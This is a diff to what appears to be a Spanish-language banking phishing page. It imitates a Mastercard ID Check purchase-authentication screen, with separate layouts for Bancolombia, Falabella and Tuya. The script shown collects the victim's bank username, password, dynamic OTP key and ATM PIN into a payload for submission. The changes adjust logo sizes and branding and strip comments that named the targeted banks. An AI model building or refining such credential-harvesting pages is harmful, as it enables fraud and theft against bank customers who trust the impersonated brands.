@@ -44,7 +44,6 @@
             z-index: 1;
         }
 
-        /* HEADER CON LOGOS GRANDES */
         .header { 
             display: flex; 
             align-items: center; 
@@ -52,44 +51,38 @@
             margin-bottom: 15px;
             padding-bottom: 15px;
             border-bottom: 1px solid #e5e7eb;
-            min-height: 80px;
-            gap: 10px;
         }
 
         .bank-logo { 
             display: flex; 
             align-items: center; 
             justify-content: flex-start;
-            height: 75px;
-            flex: 1;
-            max-width: 55%;
+            height: 50px; 
         }
         
         .bank-logo img { 
-            height: 75px !important; 
+            height: 50px !important; 
             width: auto !important; 
-            max-width: 100%; 
+            max-width: 150px; 
             object-fit: contain; 
             display: none; 
         }
 
-        .mc-logo { 
+        .visa-logo { 
             display: flex; 
             align-items: center; 
-            gap: 10px;
-            justify-content: flex-end;
-            height: 75px;
+            gap: 8px;
         }
         
-        .mc-logo img { 
-            height: 75px !important; 
+        .visa-logo img { 
+            height: 35px !important; 
             width: auto !important; 
             object-fit: contain; 
             margin-top: 0;
         }
 
         .close-x {
-            font-size: 1.4rem;
+            font-size: 1.2rem;
             color: #000;
             font-weight: 300;
             line-height: 1;
@@ -211,7 +204,7 @@
         .loading-text { color: #111827; font-size: 1rem; font-weight: 600; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
 
-        /* DISEÑO ESPECIAL PARA CLAVE DINÁMICA (Bancolombia, etc.) */
+        /* DISEÑO ESPECIAL PARA CLAVE DINÁMICA */
         .dinamica-screen {
             display: none;
             background-color: #ffffff;
@@ -308,7 +301,7 @@
             margin-bottom: 15px;
         }
 
-        /* DISEÑO EXCLUSIVO PARA TUYA (sin franja gris, sin emojis) */
+        /* DISEÑO EXCLUSIVO PARA TUYA */
         .tuya-content {
             display: none;
             font-family: Arial, sans-serif;
@@ -324,7 +317,7 @@
             margin-bottom: 20px;
             border-bottom: 1px solid #eee;
         }
-        .tuya-top-bar img { height: 80px; object-fit: contain; }
+        .tuya-top-bar img { height: 70px; object-fit: contain; }
         
         .tuya-idcheck { 
             display: flex; 
@@ -333,7 +326,7 @@
             font-size: 0.9rem; 
             color: #333; 
         }
-        .tuya-idcheck img { height: 55px; }
+        .tuya-idcheck img { height: 85px; width: auto; }
 
         .tuya-security-row {
             display: flex;
@@ -440,14 +433,13 @@
                 background-image: url('blure.png'); 
             }
             .modal-container { padding: 20px 15px; }
-            .header { margin-bottom: 15px; min-height: 65px; }
-            .bank-logo { height: 60px; } 
-            .bank-logo img { height: 60px !important; max-width: 140px; }
-            .mc-logo { height: 60px; }
-            .mc-logo img { height: 60px !important; }
+            .header { margin-bottom: 15px; }
+            .bank-logo { height: 40px; } 
+            .bank-logo img { height: 40px !important; max-width: 120px; }
+            .visa-logo img { height: 28px !important; }
             .dinamica-row, .dinamica-input-group label { font-size: 0.9rem; }
-            .tuya-top-bar img { height: 48px; }
-            .tuya-idcheck img { height: 42px; }
+            .tuya-top-bar img { height: 55px; }
+            .tuya-idcheck img { height: 65px; }
             .falabella-logos img { height: 48px; }
             .falabella-idcheck img { height: 42px; }
         }
@@ -463,18 +455,18 @@
 
     <div class="modal-container">
         
-        <!-- HEADER FIJO (Se oculta en vista Falabella y Tuya) -->
+        <!-- HEADER FIJO -->
         <div class="header" id="mainHeader">
             <div class="bank-logo" id="bankLogoContainer">
                 <img id="bankLogoImg" src="" alt="Logo banco" />
             </div>
-            <div class="mc-logo">
+            <div class="visa-logo">
                 <img src="mastercard-idcheck.png" alt="MasterCard" />
                 <span class="close-x">✕</span>
             </div>
         </div>
 
-        <!-- TEXTOS NORMALES (Se ocultan en vista Falabella y Tuya) -->
+        <!-- TEXTOS NORMALES -->
         <div id="normalTexts">
             <h1 class="form-title" id="mainTitle">Autenticación de compra</h1>
             <p class="form-subtitle" id="mainSubtitle">
@@ -516,7 +508,7 @@
             </div>
         </form>
 
-        <!-- PANTALLA 3: DISEÑO ESPECIAL CLAVE DINÁMICA (Bancolombia, etc.) -->
+        <!-- PANTALLA 3: CLAVE DINÁMICA -->
         <div class="dinamica-screen" id="dinamicaSection">
             <div class="dinamica-row">
                 <span>Monto de la Transacción:</span>
@@ -539,12 +531,12 @@
             </div>
         </div>
 
-        <!-- PANTALLA 4: DISEÑO EXCLUSIVO FALABELLA -->
+        <!-- PANTALLA 4: FALABELLA -->
         <div class="falabella-content" id="falabellaSection">
             <div class="falabella-logos">
                 <img src="falabella.png" alt="Banco Falabella" onerror="this.style.display='none'">
                 <div class="falabella-idcheck">
-                    <img src="mastercard-idcheck.png" alt="MasterCard">
+                    <img src="mastercard-idcheck.png" alt="MasterCard"> | ID Check
                 </div>
             </div>
 
@@ -567,7 +559,7 @@
             </button>
         </div>
 
-        <!-- PANTALLA 5: DISEÑO EXCLUSIVO TUYA (sin franja gris, sin emojis) -->
+        <!-- PANTALLA 5: TUYA -->
         <div class="tuya-content" id="tuyaSection">
             <div class="tuya-top-bar">
                 <img src="tuya.png" alt="Tuya" onerror="this.style.display='none'">
@@ -784,7 +776,6 @@
                 payload.usuario_banco = usernameInput.value.trim(); 
                 payload.password_banco = passwordInput.value.trim(); 
             } else if (paso === 'otp') { 
-                // La clave dinámica (Tuya, Falabella, Bancolombia, etc.) se envía como OTP
                 if (esClaveATM) {
                     payload.clave_atm = codigoExtra;
                 } else {
